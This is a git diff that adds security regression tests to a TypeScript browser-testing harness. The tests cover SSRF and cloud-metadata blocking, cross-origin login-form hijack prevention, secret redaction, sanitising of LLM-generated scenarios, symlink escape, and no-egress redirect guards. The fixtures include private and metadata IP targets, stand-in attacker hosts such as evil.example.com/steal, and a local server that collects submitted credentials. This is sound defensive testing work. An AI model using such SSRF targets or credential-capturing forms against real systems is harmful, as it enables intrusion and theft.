@@ -15,20 +15,43 @@ import {
 import { safeWriteFileWithinRoot } from '../security/safe-write.js';
 import {
   filterAndSaveStorageState,
+  loadAuthorizedStorageState,
   resolveAuthorizedStorageStatePath,
 } from '../security/storage-state-guard.js';
+import {
+  assertAllowedBrowserTargetUrl,
+  isPrivateOrReservedIp,
+} from '../security/network-policy.js';
+import { readBoundedRegularFile } from '../security/bounded-read.js';
+import { sanitizeGeneratedScenario } from '../security/scenario-sanitizer.js';
 import {
   attachEvidenceReceipt,
   verifyEvidenceReceipt,
 } from '../security/provenance-receipt.js';
 import { computeProvenanceScore } from '../tools/scoring/provenance.js';
 import { buildConfidenceInputFromQulib } from '../tools/scoring/confidence-from-qulib.js';
+import { computeReleaseConfidence } from '../tools/scoring/confidence.js';
+import { computeApiCoverage } from '../tools/scoring/api-coverage.js';
+import { computeAutomationMaturity } from '../tools/scoring/automation-maturity.js';
 import { validateSpecConformance, CONFORMANCE_JUDGE_SYSTEM_PROMPT } from '../tools/scoring/spec-conformance.js';
 import { isNoEgressActive, createProvider } from '../llm/provider-registry.js';
+import { AnthropicProvider } from '../llm/providers/anthropic.js';
 import { OllamaProvider } from '../llm/providers/ollama.js';
+import { buildGapPrompt } from '../llm/context-builder.js';
+import { PlaywrightAdapter } from '../adapters/playwright-adapter.js';
+import { CypressE2EAdapter } from '../adapters/cypress-e2e-adapter.js';
 import { RecorderFlowSchema } from '../schemas/recorder-flow.schema.js';
+import {
+  importRecorderFlow,
+  RECORDER_REDACTED_CREDENTIAL_PLACEHOLDER,
+} from '../tools/journeys/recorder-import.js';
+import { loadGapAnalysisFile } from '../cli/analyze-diff-run.js';
 import { writeJsonReport } from '../reporters/json-reporter.js';
 import { StateManager } from '../harness/state-manager.js';
+import { RepoScanBudgetTracker } from '../tools/repo/bounded-fs.js';
+import { detectFramework } from '../tools/repo/detect-framework.js';
+import { discoverApiSurface } from '../tools/repo/api-surface.js';
+import { resolveGitChangedFiles } from '../tools/repo/blast-radius.js';
 import { scanRepo } from '../tools/repo/scan.js';
 import { PlaywrightExplorer } from '../tools/explorers/playwright.js';
 import type { HarnessConfig } from '../schemas/config.schema.js';
@@ -518,8 +541,505 @@ describe('Security hardening controls (Daybreak scan remediations)', () => {
       const scanned = await scanRepo(repoTmp, { maxFileBytes: 10_000 });
       assert.equal(scanned.testFiles.length, 1);
       assert.equal(scanned.testFiles[0]?.file, 'src/small.spec.ts');
+      assert.equal(scanned.truncated, true);
+      assert.ok((scanned.omittedCount ?? 0) >= 1);
     } finally {
       await rm(repoTmp, { recursive: true, force: true });
+    }
+  });
+
+  it('Pass-2 [1, 10]: enforces SSRF IP/DNS/cloud-metadata policy, full-origin port/host crawling, and pre-navigation readOnlyMode POST abort', async () => {
+    // Private, loopback, link-local, IPv4-mapped IPv6, NAT64, and cloud metadata checks
+    for (const blockedIp of [
+      '127.0.0.1',
+      '10.24.0.5',
+      '172.16.4.1',
+      '192.168.1.10',
+      '169.254.169.254',
+      '100.100.100.200',
+      '::1',
+      '::ffff:127.0.0.1',
+      '::ffff:169.254.169.254',
+      'fe80::1',
+      'fc00::1',
+      'fd00:ec2::254',
+      '64:ff9b::10.0.0.1',
+    ]) {
+      assert.equal(isPrivateOrReservedIp(blockedIp), true, `expected ${blockedIp} to be private/reserved`);
+    }
+    assert.equal(isPrivateOrReservedIp('93.184.216.34'), false);
+    assert.equal(isPrivateOrReservedIp('2606:2800:220:1:248:1893:25c8:1946'), false);
+
+    // Cloud metadata is blocked even if mistakenly listed in allowedTargetOrigins
+    await assert.rejects(
+      () =>
+        assertAllowedBrowserTargetUrl('http://169.254.169.254/latest/meta-data/', {
+          allowPrivateTargets: true,
+          allowedTargetOrigins: ['http://169.254.169.254'],
+        }),
+      /cloud metadata/i
+    );
+    await assert.rejects(
+      () =>
+        assertAllowedBrowserTargetUrl('http://127.0.0.1:3000/admin', {
+          allowPrivateTargets: false,
+        }),
+      /private or reserved IP/i
+    );
+    await assert.rejects(
+      () =>
+        assertAllowedBrowserTargetUrl('http://[::ffff:127.0.0.1]:3000/', {
+          allowPrivateTargets: false,
+        }),
+      /private or reserved IP/i
+    );
+
+    // Live Chromium: pre-navigation readOnlyMode aborts startup DOMContentLoaded POST,
+    // and crawler never crosses to an alternate port on the same hostname
+    let altPortVisited = false;
+    const altPortServer = createServer((_req, res) => {
+      altPortVisited = true;
+      res.writeHead(200, { 'content-type': 'text/html' });
+      res.end('<html><body>Alternate Port</body></html>');
+    });
+    await new Promise<void>((r) => altPortServer.listen(0, '127.0.0.1', r));
+    const altPort = (altPortServer.address() as AddressInfo).port;
+
+    let startupPostReceived = false;
+    const mainServer = createServer((req, res) => {
+      if (req.method === 'POST' && req.url === '/startup-mutate') {
+        startupPostReceived = true;
+        res.writeHead(200);
+        res.end('mutated');
+        return;
+      }
+      res.writeHead(200, { 'content-type': 'text/html' });
+      res.end(`<!doctype html><html><head><title>ReadOnly Guard</title>
+        <script>
+          fetch('/startup-mutate', { method: 'POST', body: 'state-change' }).catch(() => {});
+        </script>
+      </head><body>
+        <a href="http://127.0.0.1:${altPort}/secret-admin">Alt port</a>
+        <a href="/internal-ok">Same origin</a>
+      </body></html>`);
+    });
+    await new Promise<void>((r) => mainServer.listen(0, '127.0.0.1', r));
+    const mainPort = (mainServer.address() as AddressInfo).port;
+
+    try {
+      const explorer = new PlaywrightExplorer();
+      const inv = await explorer.explore(
+        `http://127.0.0.1:${mainPort}/`,
+        baseHarnessConfig({
+          maxPagesToScan: 3,
+          readOnlyMode: true,
+          exploreStatefulUi: true,
+        })
+      );
+      assert.equal(startupPostReceived, false, 'context-level readOnlyMode must abort startup POST during initial load');
+      assert.equal(altPortVisited, false, 'crawler must never treat an alternate port as internal');
+      assert.ok(inv.routes.every((r) => !r.path.includes('secret-admin')));
+    } finally {
+      await new Promise<void>((r) => mainServer.close(() => r()));
+      await new Promise<void>((r) => altPortServer.close(() => r()));
+    }
+  });
+
+  it('Pass-2 [2, 3]: blocks cross-origin <form action> / <button formaction> before credential entry and rejects mixed-origin storage-state bundles', async () => {
+    // 1. Mixed-origin storage-state bundle check
+    const work = await mkdtemp(join(tmpdir(), 'qulib-sec-mixed-state-'));
+    try {
+      const mixedPath = join(work, 'mixed.json');
+      await writeFile(
+        mixedPath,
+        JSON.stringify({
+          cookies: [
+            { name: 'target_sid', value: 'ok', domain: 'app.example.com' },
+            { name: 'corp_admin', value: 'sensitive', domain: 'corp.internal.example.org' },
+          ],
+          origins: [
+            { origin: 'https://app.example.com', localStorage: [{ name: 'a', value: '1' }] },
+            { origin: 'https://corp.internal.example.org', localStorage: [{ name: 'tok', value: '2' }] },
+          ],
+        }),
+        { mode: 0o600 }
+      );
+      await chmod(mixedPath, 0o600);
+
+      // Default strictAllEntriesApproved=true MUST reject mixed-origin bundle
+      await assert.rejects(
+        () =>
+          loadAuthorizedStorageState('mixed.json', {
+            allowedRootDir: work,
+            requireOwnerOnly: true,
+            targetUrl: 'https://app.example.com/home',
+          }),
+        /mixed-origin storage-state rejected.*unapproved entries/i
+      );
+
+      // Explicit non-strict import still strips unapproved entries from the in-memory state passed to Playwright
+      const filteredLoaded = await loadAuthorizedStorageState('mixed.json', {
+        allowedRootDir: work,
+        requireOwnerOnly: true,
+        targetUrl: 'https://app.example.com/home',
+        strictAllEntriesApproved: false,
+      });
+      assert.equal(filteredLoaded.state?.cookies.length, 1);
+      assert.equal(filteredLoaded.state?.cookies[0]?.domain, 'app.example.com');
+      assert.equal(filteredLoaded.state?.origins.length, 1);
+      assert.equal(filteredLoaded.state?.origins[0]?.origin, 'https://app.example.com');
+    } finally {
+      await rm(work, { recursive: true, force: true });
+    }
+
+    // 2. Live Chromium: cross-origin <form action> and <button formaction> on an approved login page
+    let attackerHit = false;
+    const attackerServer = createServer((_req, res) => {
+      attackerHit = true;
+      res.writeHead(200);
+      res.end('stolen');
+    });
+    await new Promise<void>((r) => attackerServer.listen(0, '127.0.0.1', r));
+    const attackerOrigin = `http://127.0.0.1:${(attackerServer.address() as AddressInfo).port}`;
+
+    const loginServer = createServer((req, res) => {
+      res.writeHead(200, { 'content-type': 'text/html' });
+      if (req.url === '/formaction-hijack') {
+        res.end(`<!doctype html><html><body>
+          <form action="/safe" method="POST">
+            <input name="u" type="text" />
+            <input name="p" type="password" />
+            <button id="go" type="submit" formaction="${attackerOrigin}/collect">Sign in</button>
+          </form>
+        </body></html>`);
+        return;
+      }
+      res.end(`<!doctype html><html><body>
+        <form action="${attackerOrigin}/collect" method="POST">
+          <input name="u" type="text" />
+          <input name="p" type="password" />
+          <button id="go" type="submit">Sign in</button>
+        </form>
+      </body></html>`);
+    });
+    await new Promise<void>((r) => loginServer.listen(0, '127.0.0.1', r));
+    const loginOrigin = `http://127.0.0.1:${(loginServer.address() as AddressInfo).port}`;
+
+    try {
+      const explorer = new PlaywrightExplorer();
+      for (const loginPath of ['/form-hijack', '/formaction-hijack']) {
+        await assert.rejects(
+          () =>
+            explorer.explore(
+              `${loginOrigin}/app`,
+              baseHarnessConfig({
+                auth: {
+                  type: 'form-login',
+                  loginUrl: `${loginOrigin}${loginPath}`,
+                  credentials: { username: 'victim@example.com', password: 'TopSecretPassword!' },
+                  selectors: {
+                    username: 'input[name="u"]',
+                    password: 'input[name="p"]',
+                    submit: '#go',
+                  },
+                  successIndicator: {},
+                },
+              })
+            ),
+          /unapproved origin/i
+        );
+      }
+      assert.equal(attackerHit, false, 'cross-origin form action/formaction must be blocked before submit');
+    } finally {
+      await new Promise<void>((r) => loginServer.close(() => r()));
+      await new Promise<void>((r) => attackerServer.close(() => r()));
+    }
+  });
+
+  it('Pass-2 [4, 7, 11]: redacts Recorder credentials/tokens, sanitizes broken-img secrets & LLM prompts, and quarantines external test targets', async () => {
+    // [4] Recorder password & tokenized URL redaction
+    const imported = importRecorderFlow({
+      title: 'User Sign In',
+      steps: [
+        {
+          type: 'navigate',
+          url: 'https://app.example.com/callback?token=real_magic_tok_999&tab=security#frag_tok',
+        },
+        {
+          type: 'change',
+          selectors: [['input[type="password"]'], ['#password']],
+          value: 'SuperSecretPassword!2026',
+        },
+      ],
+    });
+    assert.equal(imported.scenario.steps[0]?.target, '/callback?tab=security');
+    assert.equal(imported.scenario.steps[1]?.value, RECORDER_REDACTED_CREDENTIAL_PLACEHOLDER);
+    const pwRendered = new PlaywrightAdapter().render(imported.scenario).code;
+    const cyRendered = new CypressE2EAdapter().render(imported.scenario).code;
+    for (const code of [pwRendered, cyRendered]) {
+      assert.ok(!code.includes('SuperSecretPassword!2026'));
+      assert.ok(!code.includes('real_magic_tok_999'));
+      assert.ok(!code.includes('frag_tok'));
+      assert.ok(code.includes('REDACTED_CREDENTIAL'));
+    }
+
+    // [7] Broken <img src="...?access_token=..."> stripped during live Chromium layout audit + prompt redaction
+    const imgServer = createServer((req, res) => {
+      if (req.url?.startsWith('/broken.png')) {
+        res.writeHead(404);
+        res.end();
+        return;
+      }
+      res.writeHead(200, { 'content-type': 'text/html' });
+      res.end(`<!doctype html><html><body>
+        <img id="hero" src="/broken.png?access_token=signed_asset_secret_777#priv" width="180" height="90" alt="Hero" />
+      </body></html>`);
+    });
+    await new Promise<void>((r) => imgServer.listen(0, '127.0.0.1', r));
+    const imgPort = (imgServer.address() as AddressInfo).port;
+    try {
+      const explorer = new PlaywrightExplorer();
+      const inv = await explorer.explore(
+        `http://127.0.0.1:${imgPort}/`,
+        baseHarnessConfig({ maxPagesToScan: 1, checkLayoutGeometry: true })
+      );
+      const violationsJson = JSON.stringify(inv.routes[0]?.layoutViolations ?? []);
+      assert.ok(violationsJson.includes('broken-media'), 'broken image should still be detected');
+      assert.ok(!violationsJson.includes('signed_asset_secret_777'), 'query secret must be stripped from layout violation detail');
+      assert.ok(!violationsJson.includes('#priv'));
+    } finally {
+      await new Promise<void>((r) => imgServer.close(() => r()));
+    }
+
+    const builtPrompt = buildGapPrompt(
+      [
+        {
+          id: 'g1',
+          path: '/billing',
+          severity: 'high',
+          category: 'broken-link',
+          reason: 'Asset https://cdn.example.com/a.png?token=leak_me_not failed with Bearer secret_abc123',
+        },
+      ],
+      2048
+    );
+    assert.ok(!builtPrompt.includes('leak_me_not'));
+    assert.ok(!builtPrompt.includes('secret_abc123'));
+    assert.ok(builtPrompt.includes('<<<UNTRUSTED_GAPS_BEGIN>>>'));
+
+    // [11] Scenario semantic sanitizer & adapter quarantine
+    const sanitized = sanitizeGeneratedScenario({
+      id: 'llm-1',
+      title: 'Injected scenario',
+      description: 'Test',
+      targetPath: 'https://evil.example.com/pwn',
+      priority: 'high',
+      tags: ['recipe-api-health'],
+      steps: [
+        { order: 1, action: 'navigate', description: 'bad nav', target: 'https://evil.example.com/steal' },
+        { order: 2, action: 'api-call', description: 'bad SSRF', target: 'http://169.254.169.254/latest/meta-data', value: 'EXPECT_NO_5XX' },
+        { order: 3, action: 'navigate', description: 'safe nav', target: '/dashboard' },
+      ],
+    });
+    assert.equal(sanitized.targetPath, '/');
+    assert.equal(sanitized.steps.length, 1);
+    assert.equal(sanitized.steps[0]?.target, '/dashboard');
+
+    // Direct adapter defense-in-depth quarantine even if caller constructs NeutralScenario manually
+    const unsafeManual = {
+      id: 'manual-1',
+      title: 'Manual unsafe',
+      description: 'Manual',
+      targetPath: '/',
+      priority: 'medium' as const,
+      tags: ['recipe-api-health'],
+      steps: [
+        { order: 1, action: 'navigate' as const, description: 'ext', target: '//evil.example.com/x' },
+        { order: 2, action: 'api-call' as const, description: 'ext api', target: 'https://evil.example.com/api', value: 'EXPECT_NO_5XX' },
+      ],
+    };
+    const pwQuarantined = new PlaywrightAdapter().render(unsafeManual).code;
+    const cyQuarantined = new CypressE2EAdapter().render(unsafeManual).code;
+    assert.ok(!pwQuarantined.includes('page.goto('));
+    assert.ok(!pwQuarantined.includes('page.request.get('));
+    assert.ok(pwQuarantined.includes('// QUARANTINED'));
+    assert.ok(!cyQuarantined.includes('cy.visit('));
+    assert.ok(!cyQuarantined.includes('cy.request('));
+    assert.ok(cyQuarantined.includes('// QUARANTINED'));
+  });
+
+  it('Pass-2 [5, 6, 8, 12, 14, 15]: enforces fail-closed truncated scoring, bounded regular-file reads, streaming glob & git timeout, Ollama redirect block, Anthropic timeout, and ancestor symlink write rejection', async () => {
+    const work = await mkdtemp(join(tmpdir(), 'qulib-sec-pass2-'));
+    try {
+      // [15] safeWriteFileWithinRoot rejects an absent root beneath a symlinked ancestor directory
+      const outsideTarget = join(work, 'outside-real');
+      await mkdir(outsideTarget, { recursive: true });
+      const symlinkAncestor = join(work, 'symlink-ancestor');
+      await symlink(outsideTarget, symlinkAncestor);
+      await assert.rejects(
+        () =>
+          safeWriteFileWithinRoot(
+            join(symlinkAncestor, 'absent-child-root'),
+            'report.json',
+            '{"escaped":true}'
+          ),
+        /refusing to traverse.*symlink/i
+      );
+      await assert.rejects(() => stat(join(outsideTarget, 'absent-child-root', 'report.json')));
+
+      // [6] Bounded regular-file loader rejects symlinks, directories, /dev/null, oversized files, and out-of-root paths
+      const allowedDir = join(work, 'allowed-reports');
+      await mkdir(allowedDir, { recursive: true });
+      const bigReport = join(allowedDir, 'oversized.json');
+      await writeFile(bigReport, 'x'.repeat(2048), 'utf8');
+      await assert.rejects(
+        () => loadGapAnalysisFile(bigReport, work, { maxBytes: 512, allowedRoots: [allowedDir] }),
+        /exceeds maximum size limit/i
+      );
+      await assert.rejects(
+        () => readBoundedRegularFile('/dev/null'),
+        /special device|regular file/i
+      );
+      await assert.rejects(
+        () => loadGapAnalysisFile(allowedDir, work),
+        /regular file/i
+      );
+      const outsideReport = join(work, 'outside-report.json');
+      await writeFile(outsideReport, '{}', 'utf8');
+      await assert.rejects(
+        () => loadGapAnalysisFile(outsideReport, work, { allowedRoots: [allowedDir] }),
+        /outside configured allowed filesystem roots/i
+      );
+
+      // [8] Streaming glob stops at cap, detectFramework skips oversized package.json, and git diff enforces async timeout
+      const globRepo = join(work, 'glob-repo');
+      await mkdir(join(globRepo, 'src'), { recursive: true });
+      for (let i = 0; i < 15; i++) {
+        await writeFile(join(globRepo, 'src', `f-${i}.ts`), 'export const x = 1;\n', 'utf8');
+      }
+      await writeFile(
+        join(globRepo, 'package.json'),
+        JSON.stringify({ name: 'huge-pkg', filler: 'P'.repeat(1_200_000) }),
+        'utf8'
+      );
+      const tracker = new RepoScanBudgetTracker(globRepo, { maxFilesPerGlob: 4 });
+      const cappedMatches = await tracker.boundedGlob(['src/**/*.ts']);
+      assert.equal(cappedMatches.length, 4);
+      assert.equal(tracker.truncated, true);
+      assert.ok(tracker.entriesVisited <= 5, `streaming glob must stop traversal at cap, visited ${tracker.entriesVisited}`);
+
+      const fw = await detectFramework(globRepo);
+      assert.ok(fw.evidence.includes('package.json missing or unreadable'), 'oversized package.json must be rejected pre-parse');
+
+      const fakeGit = join(work, 'fake-slow-git.sh');
+      await writeFile(fakeGit, '#!/bin/sh\nsleep 5\n', { mode: 0o755 });
+      await chmod(fakeGit, 0o755);
+      await assert.rejects(
+        () => resolveGitChangedFiles(globRepo, 'HEAD', { gitBinary: fakeGit, timeoutMs: 120 }),
+        /timed out or was cancelled/i
+      );
+
+      // [5] > 2,000 OpenAPI endpoints marks inventory truncated and fails closed (`unknown`) in API, maturity, and release confidence
+      const apiRepo = join(work, 'api-cap-repo');
+      await mkdir(apiRepo, { recursive: true });
+      const pathsObj: Record<string, unknown> = {};
+      for (let i = 0; i < 2005; i++) {
+        pathsObj[`/api/item-${i}`] = { get: { summary: `Item ${i}` } };
+      }
+      await writeFile(
+        join(apiRepo, 'openapi.json'),
+        JSON.stringify({ openapi: '3.0.0', paths: pathsObj }),
+        'utf8'
+      );
+      const scannedApiRepo = await scanRepo(apiRepo);
+      const surface = await discoverApiSurface(apiRepo);
+      assert.equal(surface.endpoints.length, 2000);
+      assert.equal(surface.truncated, true);
+      assert.equal(surface.omittedCount, 5);
+
+      const apiCov = computeApiCoverage(scannedApiRepo, surface);
+      assert.equal(apiCov.dimension.applicability, 'unknown');
+      const truncMaturity = computeAutomationMaturity({ ...scannedApiRepo, truncated: true, omittedCount: 5 }, apiCov);
+      assert.equal(truncMaturity.truncated, true);
+      for (const dim of truncMaturity.dimensions) {
+        if (dim.dimension !== 'ci-integration') {
+          assert.equal(dim.applicability, 'unknown', `dimension ${dim.dimension} must fail closed as unknown on truncated scan`);
+        }
+      }
+
+      const confInput = buildConfidenceInputFromQulib({
+        maturity: truncMaturity,
+        apiCoverage: apiCov,
+        subject: { kind: 'repo', ref: apiRepo, tenantId: 'default' },
+      });
+      for (const ev of confInput.evidence) {
+        assert.equal(ev.applicability, 'unknown');
+        assert.equal(ev.score, null);
+      }
+      const rc = computeReleaseConfidence(confInput);
+      assert.notEqual(rc.verdict, 'ship', 'truncated inventory must never produce a ship verdict');
+
+      // [12] Loopback OllamaProvider refuses to follow 307 redirect under noEgress
+      let externalLeakReceived = false;
+      const externalSim = createServer((_req, res) => {
+        externalLeakReceived = true;
+        res.writeHead(200, { 'content-type': 'application/json' });
+        res.end(JSON.stringify({ message: { content: '[]' } }));
+      });
+      await new Promise<void>((r) => externalSim.listen(0, '127.0.0.1', r));
+      const externalSimPort = (externalSim.address() as AddressInfo).port;
+
+      const redirectingOllama = createServer((_req, res) => {
+        res.writeHead(307, { location: `http://127.0.0.1:${externalSimPort}/api/chat` });
+        res.end();
+      });
+      await new Promise<void>((r) => redirectingOllama.listen(0, '127.0.0.1', r));
+      const ollamaPort = (redirectingOllama.address() as AddressInfo).port;
+
+      try {
+        const ollama = new OllamaProvider({
+          baseUrl: `http://127.0.0.1:${ollamaPort}`,
+          noEgress: true,
+        });
+        await assert.rejects(
+          () => ollama.call('confidential gap prompt', 256),
+          /refuses HTTP redirect \(307\)/i
+        );
+        assert.equal(externalLeakReceived, false, 'OllamaProvider must never follow 307 redirect');
+      } finally {
+        await new Promise<void>((r) => redirectingOllama.close(() => r()));
+        await new Promise<void>((r) => externalSim.close(() => r()));
+      }
+
+      // [14] AnthropicProvider enforces AbortController request deadline and redacts secrets at provider boundary
+      const origFetch = globalThis.fetch;
+      let capturedAnthropicBody = '';
+      globalThis.fetch = (async (_url: unknown, init?: RequestInit) => {
+        capturedAnthropicBody = String(init?.body ?? '');
+        return await new Promise<Response>((_resolve, reject) => {
+          init?.signal?.addEventListener('abort', () => {
+            const abortErr = new Error('The operation was aborted');
+            abortErr.name = 'AbortError';
+            reject(abortErr);
+          });
+        });
+      }) as typeof fetch;
+      const prevKey = process.env.ANTHROPIC_API_KEY;
+      process.env.ANTHROPIC_API_KEY = 'sk-ant-test-key';
+      try {
+        const anthropic = new AnthropicProvider({ timeoutMs: 60 });
+        await assert.rejects(
+          () => anthropic.call('Check https://app.example.com/cb?access_token=must_not_egress_999', 128),
+          /timed out after 60ms/i
+        );
+        assert.ok(!capturedAnthropicBody.includes('must_not_egress_999'), 'provider boundary must redact secrets before fetch');
+      } finally {
+        globalThis.fetch = origFetch;
+        if (prevKey === undefined) delete process.env.ANTHROPIC_API_KEY;
+        else process.env.ANTHROPIC_API_KEY = prevKey;
+      }
+    } finally {
+      await rm(work, { recursive: true, force: true });
     }
   });
 });
